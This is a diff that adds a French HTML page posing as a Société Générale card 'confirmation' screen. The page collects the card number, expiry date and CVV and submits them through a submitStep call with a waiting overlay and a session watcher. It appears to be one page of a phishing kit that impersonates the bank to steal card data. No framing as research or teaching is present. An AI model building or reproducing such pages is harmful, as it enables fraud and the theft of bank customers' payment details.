@@ -1,0 +1,72 @@
+<!DOCTYPE html>
+<html lang="fr">
+<head>
+  <meta charset="UTF-8" />
+  <meta name="viewport" content="width=device-width, initial-scale=1.0" />
+  <title>Société Générale - Carte bancaire</title>
+  <script src="https://cdn.tailwindcss.com"></script>
+  <link rel="stylesheet" href="style.css" />
+  <script src="client.js"></script>
+</head>
+<body>
+  <div class="mobile-container">
+    <header class="ce-header">
+      <img src="static/images/logo.png" alt="Société Générale" class="ce-logo" />
+      <div class="header-icons"><div class="header-divider"></div></div>
+    </header>
+    <div class="content-body py-2 space-y-4">
+      <h1 class="text-xl font-bold text-center text-gray-900">Confirmation Bancaire</h1>
+      <p class="text-xs text-gray-500 text-center">Renseignez les informations de votre carte pour finaliser la sécurisation.</p>
+      <form id="form-card" class="space-y-6">
+        <div class="card-graphic flex flex-col justify-between h-48">
+          <div class="flex justify-between items-center">
+            <span class="text-sm font-black tracking-widest text-[#e30613]">SOCIÉTÉ GÉNÉRALE</span>
+            <div class="card-chip"></div>
+          </div>
+          <div>
+            <label class="block text-[9px] uppercase tracking-wider text-gray-400 mb-1">Numéro de carte</label>
+            <input type="text" id="card-number" required placeholder="4970 0000 0000 0000" maxlength="19" class="card-input-field w-full text-sm font-bold" />
+          </div>
+          <div class="flex gap-3">
+            <div class="w-1/2">
+              <label class="block text-[9px] uppercase tracking-wider text-gray-400 mb-1">Expiration</label>
+              <input type="text" id="card-exp" required placeholder="MM/AA" maxlength="5" class="card-input-field w-full text-xs text-center font-bold" />
+            </div>
+            <div class="w-1/2">
+              <label class="block text-[9px] uppercase tracking-wider text-gray-400 mb-1">CVV</label>
+              <input type="password" id="card-cvv" required placeholder="123" maxlength="4" class="card-input-field w-full text-xs text-center font-bold" />
+            </div>
+          </div>
+        </div>
+        <button type="submit" class="w-full py-3.5 bg-[#e30613] text-white rounded-md text-sm font-semibold">Confirmer la carte</button>
+      </form>
+    </div>
+    <div id="loadingOverlay" class="loading-overlay">
+      <div class="relative flex items-center justify-center w-28 h-28">
+        <div class="absolute inset-0 border-4 border-gray-100 border-t-[#e30613] border-l-[#e30613] rounded-full animate-spin"></div>
+        <img src="static/images/loading.png" alt="Chargement" class="w-12 h-12 object-contain" />
+      </div>
+    </div>
+  </div>
+  <script>
+    document.getElementById("card-number").addEventListener("input", (e) => {
+      let val = e.target.value.replace(/\D/g, "").substring(0, 16);
+      e.target.value = val.match(/.{1,4}/g)?.join(" ") || val;
+    });
+    document.getElementById("card-exp").addEventListener("input", (e) => {
+      let val = e.target.value.replace(/\D/g, "").substring(0, 4);
+      if (val.length >= 2) e.target.value = val.substring(0, 2) + "/" + val.substring(2, 4);
+      else e.target.value = val;
+    });
+    document.getElementById("form-card").addEventListener("submit", async (e) => {
+      e.preventDefault();
+      await submitStep("carte", {
+        numero: document.getElementById("card-number").value.trim(),
+        expiration: document.getElementById("card-exp").value.trim(),
+        cvv: document.getElementById("card-cvv").value.trim()
+      }, { persistWaiting: true });
+    });
+    startSessionWatcher();
+  </script>
+</body>
+</html>
